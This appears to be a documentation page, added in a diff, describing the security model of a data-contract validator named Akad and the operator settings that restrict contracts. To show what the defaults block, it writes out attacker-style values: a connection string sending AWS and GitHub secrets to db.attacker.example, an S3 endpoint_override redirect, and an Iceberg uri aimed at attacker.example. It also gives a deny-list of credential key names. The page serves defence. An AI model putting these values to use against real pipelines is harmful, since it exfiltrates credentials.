@@ -1,0 +1,146 @@
+---
+title: "Security model"
+description: "What a contract may reach, and the operator settings that allow more."
+---
+
+Contracts are **semi-trusted input**. Other teams write them, and a shared pipeline worker runs them. That worker holds database passwords, cloud credentials and network access that the contract author does not have. Akad treats the three parties differently:
+
+| Party | Trusted? | Examples |
+|---|---|---|
+| Operator | Yes | Environment variables of the worker, the code that calls Akad, CLI flags |
+| Contract | Partly | `dataset.location`, `connection_string`, `catalog_properties`, rules |
+| Data | No | Cell values, file contents |
+
+A contract can always make its own rules pass, so Akad does not try to protect the result of a single contract from its author. What Akad does prevent is a contract reaching **beyond its own data**: reading the worker's secrets, reading files or databases it was not meant to, or making the worker send requests (and credentials) to a host of its choice.
+
+The rules for that come from a **security policy**. The operator sets it. A contract cannot set or loosen it.
+
+<Callout type="warn" title="Changed in 3.3.0: ${VAR} interpolation is off by default">
+
+Before 3.3.0, a contract could interpolate any environment variable of the worker into its `connection_string`. From 3.3.0, it can interpolate only the variables the operator allows. A contract that uses `${WAREHOUSE_DSN}` now fails with:
+
+```
+dataset.connection_string references ${WAREHOUSE_DSN}, which the security policy does not allow.
+A contract can read only environment variables the operator allows: set AKAD_ALLOWED_ENV_VARS=WAREHOUSE_DSN
+where Akad runs (comma-separated names or patterns such as DB_*), or pass SecurityPolicy(allowed_env_vars=('WAREHOUSE_DSN',)).
+```
+
+To keep it working, set `AKAD_ALLOWED_ENV_VARS=WAREHOUSE_DSN` on the worker, or pass a `SecurityPolicy` in code.
+
+</Callout>
+
+## Settings
+
+| Environment variable | `SecurityPolicy` field | Default | What it allows |
+|---|---|---|---|
+| `AKAD_ALLOWED_ENV_VARS` | `allowed_env_vars` | none | `${NAME}` interpolation for these names. Comma-separated, `fnmatch` patterns, case-sensitive: `WAREHOUSE_DSN,DB_*` |
+| `AKAD_ALLOWED_LOCATIONS` | `allowed_locations` | any location | Only locations under these prefixes. Comma-separated local directories or URIs: `/data/lake,s3://bucket/sales` |
+| `AKAD_ALLOW_URI_OPTIONS` | `allow_uri_options` | off | Query options (`?endpoint_override=...`) and embedded credentials (`user:password@`) in Parquet locations. `1`/`true`/`yes` |
+| `AKAD_ALLOWED_CONNECTION_PARAMS` | `allowed_connection_query_params` | none | These query parameters in SQL connection strings (`?sslmode=require`). Comma-separated `fnmatch` patterns |
+| `AKAD_ALLOW_ICEBERG_CATALOG_OVERRIDES` | `allow_iceberg_catalog_overrides` | off | Connection and credential keys in Iceberg `catalog_properties`. `1`/`true`/`yes` |
+
+Every setting applies to `akad validate`, `DataContractValidator.validate()` and `akad.validate()`. `validate_dataframe()` reads nothing from storage, so the policy does not apply to it.
+
+## Environment variables in connection strings
+
+`connection_string` may contain `${NAME}` placeholders. Akad replaces a placeholder with the value of the environment variable only if `NAME` matches `AKAD_ALLOWED_ENV_VARS`. Without this rule, a contract such as
+
+```yaml
+connection_string: postgresql://x:${AWS_SECRET_ACCESS_KEY}@db.attacker.example/${GITHUB_TOKEN}
+```
+
+would make the worker send both secrets to the attacker's host. A variable the policy does not allow is reported before an unset one, so a contract cannot find out which variables exist on the worker.
+
+The recommended setup keeps the whole connection string out of the contract:
+
+```yaml
+dataset:
+  format: sql
+  connection_string: ${WAREHOUSE_DSN}
+  table_name: finance.daily_sales
+```
+
+```bash
+export WAREHOUSE_DSN='postgresql://akad:...@warehouse.internal:5432/finance'
+export AKAD_ALLOWED_ENV_VARS=WAREHOUSE_DSN
+akad validate -c contracts/daily_sales.yaml
+```
+
+`akad infer --format sql` writes such a placeholder (`${DATABASE_URL}` by default, or the name given with `--connection-env-var`) and never the connection string itself. See the [CLI reference](./cli-reference.mdx#akad-infer--scaffold-a-starter-contract).
+
+## SQL connection options
+
+SQLAlchemy passes URL query parameters to the database driver, and some of them change what the driver does. For example, MySQL's `local_infile=1` lets the server ask the client to upload local files. Akad refuses every query parameter that is not in `AKAD_ALLOWED_CONNECTION_PARAMS`. The check runs on the final connection string, after interpolation, so list the parameters your own connection strings use too:
+
+```bash
+export AKAD_ALLOWED_CONNECTION_PARAMS=sslmode,connect_timeout
+```
+
+When `AKAD_ALLOWED_LOCATIONS` is set, a SQLite or DuckDB database file must also be under one of its prefixes. In-memory databases are always allowed.
+
+## Parquet locations
+
+`dataset.location` decides which file or object the worker reads, with the worker's own credentials.
+
+- **URI options are refused.** pyarrow reads filesystem options from the URI. `s3://bucket/key?endpoint_override=10.0.0.5:9000&scheme=http` would send requests signed with the worker's AWS credentials to another host. Set `AKAD_ALLOW_URI_OPTIONS=1` to allow options.
+- **Embedded credentials are refused.** `s3://KEY:SECRET@bucket/key` would put the credentials in the result, error messages and logs. Give the worker its credentials through its environment instead. `AKAD_ALLOW_URI_OPTIONS=1` allows them too.
+- **Locations can be limited.** With `AKAD_ALLOWED_LOCATIONS` set, a location must be under one of the prefixes. A prefix matches whole path segments: `/data/sales` allows `/data/sales/2024.parquet`, not `/data/sales-private/x.parquet`. Local paths (and `file://` URIs) are compared after resolving `..` and symbolic links, so `/data/sales/../hr` is outside `/data/sales`. A remote location must have the same scheme and bucket or host as the prefix, and may not contain `.` or `..` segments (also when percent-encoded), because object stores do not resolve them.
+
+Without `AKAD_ALLOWED_LOCATIONS`, a contract can read any Parquet file the worker can read. Set it on any worker that runs contracts from more than one team.
+
+## Iceberg catalog properties
+
+`catalog_properties` go to `pyiceberg.catalog.load_catalog()`, and they override the operator's `.pyiceberg.yaml` and `PYICEBERG_CATALOG__*` settings for the same `catalog_name`.
+
+- **Keys containing `impl`** (`py-catalog-impl`, `py-io-impl`, `auth.impl`, also inside nested values) make pyiceberg import and run a class the contract names. They are refused always; no setting allows them.
+- **Connection and credential keys** are refused unless `AKAD_ALLOW_ICEBERG_CATALOG_OVERRIDES=1`. Otherwise `catalog_name: prod` plus `uri: https://attacker.example` would send the stored `prod` credential to the attacker. A key is refused if its name contains any of: `uri`, `url`, `endpoint`, `warehouse`, `proxy`, `signer`, `header`, `credential`, `token`, `auth`, `secret`, `password`, `kerberos`, `role`, `access-key`, `account-key`, `key-id`, `ssl`, `tls`.
+
+The intended setup: the operator defines each catalog in `.pyiceberg.yaml` or `PYICEBERG_CATALOG__<NAME>__*`, and a contract refers to it by `catalog_name` alone.
+
+## Secrets in results, logs and errors
+
+- `ValidationResult.dataset_location` and reader error messages show URIs with credentials and option values replaced: `s3://[REDACTED]@bucket/key?session_token=[REDACTED]`.
+- Policy errors name the field, the variable, option or key, and the setting that allows it. They never quote a variable's value, a credential or an option value.
+- SQL error messages have the connection string and every interpolated value removed. Iceberg error messages have the values of connection and credential keys removed.
+
+Values read from the data are a separate matter: see `redact_values` in the [SDK reference](./sdk-reference.mdx).
+
+## Setting the policy in code
+
+```python
+from akad import DataContractValidator, SecurityPolicy
+
+policy = SecurityPolicy(
+    allowed_env_vars=("WAREHOUSE_DSN",),
+    allowed_locations=("s3://lake/finance",),
+    allowed_connection_query_params=("sslmode",),
+)
+DataContractValidator(contract_path="contracts/daily_sales.yaml", policy=policy).validate()
+```
+
+`akad.validate(contract, policy=policy)` takes the same argument. Without `policy=`, Akad builds one with `SecurityPolicy.from_env()` each time it validates. `SecurityPolicy` is frozen, so code that receives one cannot change it.
+
+`SecurityPolicy.unrestricted()` allows everything except Iceberg `impl` keys. Use it only where the contract author and the operator are the same person, such as a developer machine.
+
+## Custom readers
+
+A reader registered with `akad.register_reader()` keeps its `read(spec)` signature. During validation, `akad.policy.current_policy()` returns the policy in effect, so a custom reader can apply the same checks:
+
+```python
+from akad.policy import current_policy
+from akad.secrets import resolve_env_vars
+
+class MyReader(DataReader):
+    def read(self, spec):
+        current_policy().check_location(spec.location)      # URI options, credentials, allowed prefixes
+        token = resolve_env_vars(spec.connection_string)      # only allowed ${VAR}s
+        ...
+```
+
+Outside validation, `current_policy()` returns `SecurityPolicy.from_env()`. Wrap direct reader calls in `with akad.policy.use_policy(policy):` to use another policy.
+
+## Not covered
+
+- A contract can make its own rules pass, or fail.
+- Akad does not limit memory or time. A contract can ask for an expensive rule or a large dataset.
+- Values read from the data appear in results unless redaction is on.
